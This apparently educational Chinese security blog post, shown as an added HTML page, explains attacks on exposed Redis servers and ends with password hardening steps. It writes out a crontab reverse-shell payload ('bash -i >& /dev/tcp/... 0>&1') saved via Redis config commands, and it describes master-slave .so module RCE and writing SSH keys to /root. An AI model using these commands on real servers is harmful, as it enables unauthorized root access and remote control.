@@ -1,0 +1,340 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="dark"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>通过Redis入侵服务器理论思路 | Cat's Blog</title><meta name="author" content="Cat's"><meta name="copyright" content="Cat's"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#0d0d0d"><meta name="description" content="未知功，焉知防关于Redis的攻击手法有：  redis未授权访问漏洞  利用redis写webshell  利用“公私钥”认证获取root权限  利用crontab反弹shell   Redis介绍简单来说redis就是一个Key-Value类型的数据库，redis所有数据全部在内存中进行操作，并且他可以将内存中的数据定期存储在磁盘中，并且支持保存多种数据结构（String、hash、lis">
+<meta property="og:type" content="article">
+<meta property="og:title" content="通过Redis入侵服务器理论思路">
+<meta property="og:url" content="https://lly-1122.github.io/catblog/2026/10/28/%E9%80%9A%E8%BF%87Redis%E5%85%A5%E4%BE%B5%E6%9C%8D%E5%8A%A1%E5%99%A8%E7%90%86%E8%AE%BA%E6%80%9D%E8%B7%AF/index.html">
+<meta property="og:site_name" content="Cat&#39;s Blog">
+<meta property="og:description" content="未知功，焉知防关于Redis的攻击手法有：  redis未授权访问漏洞  利用redis写webshell  利用“公私钥”认证获取root权限  利用crontab反弹shell   Redis介绍简单来说redis就是一个Key-Value类型的数据库，redis所有数据全部在内存中进行操作，并且他可以将内存中的数据定期存储在磁盘中，并且支持保存多种数据结构（String、hash、lis">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://lly-1122.github.io/catblog/img/avatar.jpg">
+<meta property="article:published_time" content="2026-10-28T16:06:23.000Z">
+<meta property="article:modified_time" content="2026-12-09T14:52:25.661Z">
+<meta property="article:author" content="Cat&#39;s">
+<meta property="article:tag" content="应急响应">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://lly-1122.github.io/catblog/img/avatar.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "通过Redis入侵服务器理论思路",
+  "url": "https://lly-1122.github.io/catblog/2026/10/28/%E9%80%9A%E8%BF%87Redis%E5%85%A5%E4%BE%B5%E6%9C%8D%E5%8A%A1%E5%99%A8%E7%90%86%E8%AE%BA%E6%80%9D%E8%B7%AF/",
+  "image": "https://lly-1122.github.io/catblog/img/avatar.jpg",
+  "datePublished": "2026-10-28T16:06:23.000Z",
+  "dateModified": "2026-12-09T14:52:25.661Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Cat's",
+      "url": "https://lly-1122.github.io/catblog"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/catblog/img/favicon.png"><link rel="canonical" href="https://lly-1122.github.io/catblog/2026/10/28/%E9%80%9A%E8%BF%87Redis%E5%85%A5%E4%BE%B5%E6%9C%8D%E5%8A%A1%E5%99%A8%E7%90%86%E8%AE%BA%E6%80%9D%E8%B7%AF/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/catblog/css/index.css?v=5.7.0"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free@7.3.1/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        const data = { value }
+
+        if (ttl != null) {
+          data.expiry = Date.now() + ttl * 86400000
+        }
+
+        localStorage.setItem(key, JSON.stringify(data))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return
+
+        try {
+          const data = JSON.parse(itemStr)
+
+          if (data.expiry && Date.now() > data.expiry) {
+            localStorage.removeItem(key)
+            return
+          }
+
+          return data.value
+        } catch {
+          localStorage.removeItem(key)
+        }
+      }
+    }
+
+    const scriptCache = new Map()
+    const cssCache = new Map()
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => {
+        if (scriptCache.has(url)) {
+          return scriptCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const script = document.createElement('script')
+
+          script.src = url
+          script.async = true
+
+          for (const key in attr) {
+            script.setAttribute(key, attr[key])
+          }
+
+          script.onload = resolve
+          script.onerror = reject
+
+          document.head.appendChild(script)
+        })
+
+        scriptCache.set(url, promise)
+
+        return promise
+      },
+      getCSS: (url, id) => {
+        if (cssCache.has(url)) {
+          return cssCache.get(url)
+        }
+
+        const promise = new Promise((resolve, reject) => {
+          const link = document.createElement('link')
+
+          link.rel = 'stylesheet'
+          link.href = url
+
+          if (id) {
+            link.id = id
+          }
+
+          link.onload = resolve
+          link.onerror = reject
+
+          document.head.appendChild(link)
+        })
+
+        cssCache.set(url, promise)
+
+        return promise
+      },
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const metaThemeColor = document.querySelector('meta[name="theme-color"]')
+      const activateDarkMode = () => {
+        document.documentElement.dataset.theme = 'dark'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.dataset.theme = 'light'
+        if (metaThemeColor !== null) {
+          metaThemeColor.setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/catblog/',
+  algolia: undefined,
+  localSearch: undefined,
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid@4.13.0/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '通过Redis入侵服务器理论思路',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 8.1.2"></head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/catblog/img/avatar.jpg" onerror="this.onerror=null;this.src='/catblog/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/catblog/archives/"><div class="headline">文章</div><div class="length-num">94</div></a><a href="/catblog/tags/"><div class="headline">标签</div><div class="length-num">64</div></a><a href="/catblog/categories/"><div class="headline">分类</div><div class="length-num">12</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/catblog/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/"><i class="fa-fw fas fa-shield-alt"></i><span> 网络安全</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E6%AF%94%E8%B5%9B/"><i class="fa-fw fas fa-trophy"></i><span> 比赛</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/"><i class="fa-fw fas fa-database"></i><span> 数据库</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E9%9A%8F%E8%AE%B0/"><i class="fa-fw fas fa-pen-to-square"></i><span> 随记</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg fixed" id="page-header"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/catblog/"><span class="site-name">Cat's Blog</span></a><a class="nav-page-title" href="/catblog/"><span class="site-name">通过Redis入侵服务器理论思路</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page" href="/catblog/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/"><i class="fa-fw fas fa-shield-alt"></i><span> 网络安全</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E6%AF%94%E8%B5%9B/"><i class="fa-fw fas fa-trophy"></i><span> 比赛</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E6%95%B0%E6%8D%AE%E5%BA%93/"><i class="fa-fw fas fa-database"></i><span> 数据库</span></a></div><div class="menus_item"><a class="site-page" href="/catblog/categories/%E9%9A%8F%E8%AE%B0/"><i class="fa-fw fas fa-pen-to-square"></i><span> 随记</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">通过Redis入侵服务器理论思路</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="fa-fw post-meta-icon far fa-calendar-alt"></i><span class="post-meta-label">发表于</span><time datetime="2026-10-28T16:06:23.000Z" title="发表于 2026-10-28 16:06:23">2026-10-28</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/catblog/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/">网络安全</a><i class="fas fa-angle-right post-meta-separator"></i><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/catblog/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">应急响应</a><i class="fas fa-angle-right post-meta-separator"></i><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/catblog/categories/%E7%BD%91%E7%BB%9C%E5%AE%89%E5%85%A8/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/%E7%9F%A5%E8%AF%86%E8%A1%A5%E5%85%85/">知识补充</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><span id="more"></span>
+
+<h2 id="未知功，焉知防"><a href="#未知功，焉知防" class="headerlink" title="未知功，焉知防"></a>未知功，焉知防</h2><p>关于Redis的攻击手法有：</p>
+<ul>
+<li><p>redis未授权访问漏洞</p>
+</li>
+<li><p>利用redis写webshell</p>
+</li>
+<li><p>利用“公私钥”认证获取root权限</p>
+</li>
+<li><p>利用crontab反弹shell</p>
+</li>
+</ul>
+<h2 id="Redis介绍"><a href="#Redis介绍" class="headerlink" title="Redis介绍"></a>Redis介绍</h2><p>简单来说redis就是一个Key-Value类型的数据库，redis所有数据全部在内存中进行操作，并且他可以将内存中的数据定期存储在磁盘中，并且支持保存多种数据结构（String、hash、list等）。</p>
+<h2 id="Redis漏洞"><a href="#Redis漏洞" class="headerlink" title="Redis漏洞"></a>Redis漏洞</h2><h3 id="1、未授权漏洞"><a href="#1、未授权漏洞" class="headerlink" title="1、未授权漏洞"></a>1、未授权漏洞</h3><p>Redis在默认情况下，会绑定在0.0.0.0:6379，如果没有采用限制IP访问，就会将Redis服务暴露在公网删个，并且在没有设置密码认证的情况下，会导致任意用户未授权访问Redis以及读取Redis数据并写入公钥进行远程连接等。</p>
+<p>当那到数据库权限是不会满足我们的我们的目标只有一个getshell</p>
+<p>目前比较流行的两个方法就是，第一种定时计划反弹shell、第二种利用主从复制rce。</p>
+<h3 id="2、定时计划反弹shell"><a href="#2、定时计划反弹shell" class="headerlink" title="2、定时计划反弹shell"></a>2、定时计划反弹shell</h3><p>1）set x “\n* * * * * bash -i &gt;&amp; &#x2F;dev&#x2F;tcp&#x2F;1.1.1.1&#x2F;888 0&gt;&amp;1\n”</p>
+<p>2）config set dir &#x2F;var&#x2F;spool&#x2F;cron&#x2F;</p>
+<p>3）config set dbfilename root</p>
+<p>4）save</p>
+<p>6 .x 是这样：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">172.20.102.116:8001&gt; config set dir /var/spool/cron</span><br><span class="line">OK</span><br><span class="line">172.20.102.116:8001&gt; config set dbfilename root</span><br><span class="line">OK</span><br><span class="line">172.20.102.116:8001&gt; set x &quot;\n* * * * * bash -i &gt;&amp; /dev/tcp/172.20.102.101/777 0&gt;&amp;1\n&quot;</span><br><span class="line">(error) MOVED 16287 172.20.102.116:8003</span><br><span class="line">172.20.102.116:8001&gt; set -.- &quot;\n* * * * * bash -i &gt;&amp; /dev/tcp/172.20.102.101/777 0&gt;&amp;1\n&quot;</span><br><span class="line">OK</span><br></pre></td></tr></table></figure>
+
+<p><img src="/catblog/img/auto/bba50a6f38b016dd.png"></p>
+<p>这个计划反弹shell很典型，但是一般情况下数据库这种东西都是会设置密码的，并且设置的密码难度也不一般。</p>
+<h3 id="3、利用主从复制rce"><a href="#3、利用主从复制rce" class="headerlink" title="3、利用主从复制rce"></a>3、利用主从复制rce</h3><p>漏洞存在4.x、5.x版本中，Redis提供了主从模式，主从模式指使用了一个redis作为主机，其他的作为备份机，主机从机数据都是一样的，从机只负责读，主机只负责写。在Redis 4.x之后，通过外部拓展，可以实现在redis中实现一个新的Redis命令，构造恶意.so文件。在两个Redis实例设置主从模式的时候，Redis的主机实例通过FULLRESYNC通过文件到从机上。在从机上加载恶意so文件，即可执行命令。</p>
+<p>不过也仅仅是适用于5.x和4.x版本，在6.x版本之后就不行了，如果使用他就会这样：</p>
+<p><img src="/catblog/img/auto/e64cfdb3614ecbea.png"></p>
+<p>一直在等待</p>
+<p>后期打算试一下4.x和5.x的版本的，因为这是第一次写这种找漏洞的笔记。</p>
+<h4 id="3-1漏洞原理"><a href="#3-1漏洞原理" class="headerlink" title="3.1漏洞原理"></a>3.1漏洞原理</h4><p>Redis未授权在4.x和5.0.5以前的版本，我们可以使用master&#x2F;slave模式加载远程模块，通过动态链接库的方式任意执行命令。其实这里的动态链接库和MySQL的UDF（用户自定义函数）很像，MySQL有个漏洞也是利用动态链接库（这个动态链路库主要的作用就是简化在写程序时写入的重复性参数，而MySQL5.x版本之前有个功能漏洞，就是通过这个动态链路库加载攻击者自定义的函数，比如sys_eval参数让数据库能够执行所有shell命令）。</p>
+<p><strong>正好，Redis4.x之后，Redis新增了模块功能，通过外部扩展，可以实现在Redis中实现一个新的Redis命令，通过写C语言编译加载恶意的.so文件，达到代码执行的目的。</strong></p>
+<h4 id="不过以上的所有方法都要在两个条件下："><a href="#不过以上的所有方法都要在两个条件下：" class="headerlink" title="不过以上的所有方法都要在两个条件下："></a>不过以上的所有方法都要在两个条件下：</h4><ul>
+<li><p>未授权访问：未启用认证功能或认证密码为空，用户可以直接连接</p>
+</li>
+<li><p>授权访问：能通过弱口令认证或者直接知道认证密码访问到Redis服务器</p>
+</li>
+</ul>
+<p>如果想尝试，可以使用这个工具：</p>
+<p><a target="_blank" rel="noopener" href="https://github.com/n0b0dyCN/RedisModules-ExecuteCommand">GitHub - n0b0dyCN&#x2F;RedisModules-ExecuteCommand：帮助您编写 redis 模块的工具、实用程序和脚本！</a></p>
+<p>他是<a target="_blank" rel="noopener" href="https://github.com/RedisLabsModules/RedisModulesSDK">GitHub - RedisLabsModules&#x2F;RedisModulesSDK：帮助您编写 Redis 模块的工具、实用程序和脚本！</a>分支</p>
+<p>我在入侵的过程中发现一个有趣的问题，就是在22国赛的redis上是叫我们搭建一个redis集群的，然后密码也没有设置，我今天搭建了一个，结果呢，我一下子就进去了，然后还能切换到&#x2F;root&#x2F;.ssh目录下，我还能直接写</p>
+<p><img src="/catblog/img/auto/a0354101f985a742.png"></p>
+<p>2025&#x2F;02&#x2F;27 20:58</p>
+<p>之后直接访问</p>
+<p><img src="/catblog/img/auto/a7449e5a428e5f78.png"></p>
+<p>说实话，我说过直接启动redis不装集群，切换到&#x2F;root&#x2F;.ssh目录不会成功：</p>
+<p><img src="/catblog/img/auto/014b8fdbdc5bd28b.png"></p>
+<h2 id="安全防护"><a href="#安全防护" class="headerlink" title="安全防护"></a>安全防护</h2><p>说完入侵再来说说安全方面，其实安全方面也很简单，只需要设置更强壮的密码就好了，并且对数据库的权限进行相应的限制。这里写个简单的就加强密码吧</p>
+<h3 id="实例"><a href="#实例" class="headerlink" title="实例"></a>实例</h3><p>我们可以通过以下命令查看是否设置了密码验证：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">127.0.0.1:6379&gt; CONFIG get requirepass</span><br><span class="line">1) &quot;requirepass&quot;</span><br><span class="line">2) &quot;&quot;</span><br></pre></td></tr></table></figure>
+
+<p>在默认情况下requirepass参数是空的，这就意味着你无需通过密码验证就可以连接redis服务。</p>
+<p>你可以通过一下命令修改参数</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">127.0.0.1:6379&gt; CONFIG set requirepass &quot;runoob&quot;</span><br><span class="line">OK</span><br><span class="line">127.0.0.1:6379&gt; CONFIG get requirepass</span><br><span class="line">1) &quot;requirepass&quot;</span><br><span class="line">2) &quot;runoob&quot;</span><br></pre></td></tr></table></figure>
+
+<p>设置密码后，客户端连接 redis 服务就需要密码验证，否则无法执行命令。</p>
+<h3 id="语法"><a href="#语法" class="headerlink" title="语法"></a>语法</h3><p>AUTH 命令基本语法格式如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">127.0.0.1:6379&gt; AUTH password</span><br></pre></td></tr></table></figure>
+
+<h3 id="实例-1"><a href="#实例-1" class="headerlink" title="实例"></a>实例</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">127.0.0.1:6379&gt; AUTH &quot;runoob&quot;</span><br><span class="line">OK</span><br><span class="line">127.0.0.1:6379&gt; SET mykey &quot;Test value&quot;</span><br><span class="line">OK</span><br><span class="line">127.0.0.1:6379&gt; GET mykey</span><br><span class="line">&quot;Test value&quot;</span><br></pre></td></tr></table></figure></article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="https://lly-1122.github.io/catblog">Cat's</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="https://lly-1122.github.io/catblog/2026/10/28/%E9%80%9A%E8%BF%87Redis%E5%85%A5%E4%BE%B5%E6%9C%8D%E5%8A%A1%E5%99%A8%E7%90%86%E8%AE%BA%E6%80%9D%E8%B7%AF/">https://lly-1122.github.io/catblog/2026/10/28/%E9%80%9A%E8%BF%87Redis%E5%85%A5%E4%BE%B5%E6%9C%8D%E5%8A%A1%E5%99%A8%E7%90%86%E8%AE%BA%E6%80%9D%E8%B7%AF/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="https://lly-1122.github.io/catblog" target="_blank">Cat's Blog</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/catblog/tags/%E5%BA%94%E6%80%A5%E5%93%8D%E5%BA%94/">应急响应</a></div><div class="post-share"><div class="social-share" data-image="/catblog/img/avatar.jpg" data-sites="facebook,x,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc@1.1.6/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related  no-desc" href="/catblog/2026/10/28/RCE%E4%BB%A3%E7%A0%81%E5%8F%8A%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" title="RCE代码及命令执行"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">RCE代码及命令执行</div></div></div></a><a class="pagination-related  no-desc" href="/catblog/2026/10/28/%E5%85%B3%E4%BA%8ELD_PRELOAD%E5%8F%98%E9%87%8F/" title="关于LD_PRELOAD变量"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">关于LD_PRELOAD变量</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related no-desc" href="/catblog/2026/10/28/linux%E7%B3%BB%E7%BB%9F%E6%96%87%E4%BB%B6/" title="linux系统文件"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">linux系统文件</div></div></div></a><a class="pagination-related no-desc" href="/catblog/2026/10/28/%E9%BB%91%E9%93%BE%E6%A6%82%E8%BF%B0/" title="黑链概述"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">黑链概述</div></div></div></a><a class="pagination-related no-desc" href="/catblog/2026/10/28/%E6%B0%B8%E6%81%92%E4%B9%8B%E8%93%9D/" title="永恒之蓝"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">永恒之蓝</div></div></div></a><a class="pagination-related no-desc" href="/catblog/2026/10/28/Cookie%E6%B3%A8%E5%85%A5%E9%BB%91%E9%93%BE/" title="Cookie注入黑链"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">Cookie注入黑链</div></div></div></a><a class="pagination-related no-desc" href="/catblog/2026/10/28/FCKeditor%E7%BC%96%E8%BE%91%E5%99%A8%E6%BC%8F%E6%B4%9E%E5%88%A9%E7%94%A8/" title="FCKeditor编辑器漏洞利用"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">FCKeditor编辑器漏洞利用</div></div></div></a><a class="pagination-related no-desc" href="/catblog/2026/10/28/RCE%E4%BB%A3%E7%A0%81%E5%8F%8A%E5%91%BD%E4%BB%A4%E6%89%A7%E8%A1%8C/" title="RCE代码及命令执行"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-10-28</div><div class="info-item-2">RCE代码及命令执行</div></div></div></a></div></div><hr class="custom-hr"/><div id="post-comment"><div class="comment-head"><div class="comment-headline"><i class="fas fa-comments fa-fw"></i><span> 评论</span></div></div><div class="comment-wrap"><div><div id="giscus-wrap"></div></div></div></div></div><div class="aside-content" id="aside-content"><div class="card-widget card-info text-center"><div class="avatar-img"><img src="/catblog/img/avatar.jpg" onerror="this.onerror=null;this.src='/catblog/img/friend_404.gif'" alt="avatar"/></div><div class="author-info-name">Cat's</div><div class="author-info-description">网络安全 / 运维 / 渗透测试笔记</div><div class="site-data"><a href="/catblog/archives/"><div class="headline">文章</div><div class="length-num">94</div></a><a href="/catblog/tags/"><div class="headline">标签</div><div class="length-num">64</div></a><a href="/catblog/categories/"><div class="headline">分类</div><div class="length-num">12</div></a></div></div><div class="sticky_layout"><div class="card-widget" id="card-toc"><div class="item-headline"><i class="fas fa-stream"></i><span>目录</span><span class="toc-percentage"></span></div><div class="toc-content"><ol class="toc"><li class="toc-item toc-level-2"><a class="toc-link" href="#%E6%9C%AA%E7%9F%A5%E5%8A%9F%EF%BC%8C%E7%84%89%E7%9F%A5%E9%98%B2"><span class="toc-number">1.</span> <span class="toc-text">未知功，焉知防</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Redis%E4%BB%8B%E7%BB%8D"><span class="toc-number">2.</span> <span class="toc-text">Redis介绍</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#Redis%E6%BC%8F%E6%B4%9E"><span class="toc-number">3.</span> <span class="toc-text">Redis漏洞</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#1%E3%80%81%E6%9C%AA%E6%8E%88%E6%9D%83%E6%BC%8F%E6%B4%9E"><span class="toc-number">3.1.</span> <span class="toc-text">1、未授权漏洞</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#2%E3%80%81%E5%AE%9A%E6%97%B6%E8%AE%A1%E5%88%92%E5%8F%8D%E5%BC%B9shell"><span class="toc-number">3.2.</span> <span class="toc-text">2、定时计划反弹shell</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#3%E3%80%81%E5%88%A9%E7%94%A8%E4%B8%BB%E4%BB%8E%E5%A4%8D%E5%88%B6rce"><span class="toc-number">3.3.</span> <span class="toc-text">3、利用主从复制rce</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#3-1%E6%BC%8F%E6%B4%9E%E5%8E%9F%E7%90%86"><span class="toc-number">3.3.1.</span> <span class="toc-text">3.1漏洞原理</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%8D%E8%BF%87%E4%BB%A5%E4%B8%8A%E7%9A%84%E6%89%80%E6%9C%89%E6%96%B9%E6%B3%95%E9%83%BD%E8%A6%81%E5%9C%A8%E4%B8%A4%E4%B8%AA%E6%9D%A1%E4%BB%B6%E4%B8%8B%EF%BC%9A"><span class="toc-number">3.3.2.</span> <span class="toc-text">不过以上的所有方法都要在两个条件下：</span></a></li></ol></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%89%E5%85%A8%E9%98%B2%E6%8A%A4"><span class="toc-number">4.</span> <span class="toc-text">安全防护</span></a><ol class="toc-child"><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E4%BE%8B"><span class="toc-number">4.1.</span> <span class="toc-text">实例</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E8%AF%AD%E6%B3%95"><span class="toc-number">4.2.</span> <span class="toc-text">语法</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#%E5%AE%9E%E4%BE%8B-1"><span class="toc-number">4.3.</span> <span class="toc-text">实例</span></a></li></ol></li></ol></div></div><div class="card-widget card-recent-post"><div class="item-headline"><i class="fas fa-history"></i><span>最新文章</span></div><div class="aside-list"><div class="aside-list-item no-cover"><div class="content"><a class="title" href="/catblog/2026/11/14/gameshell5/" title="gameshell5">gameshell5</a><time datetime="2026-11-14T00:27:43.000Z" title="发表于 2026-11-14 00:27:43">2026-11-14</time></div></div><div class="aside-list-item no-cover"><div class="content"><a class="title" 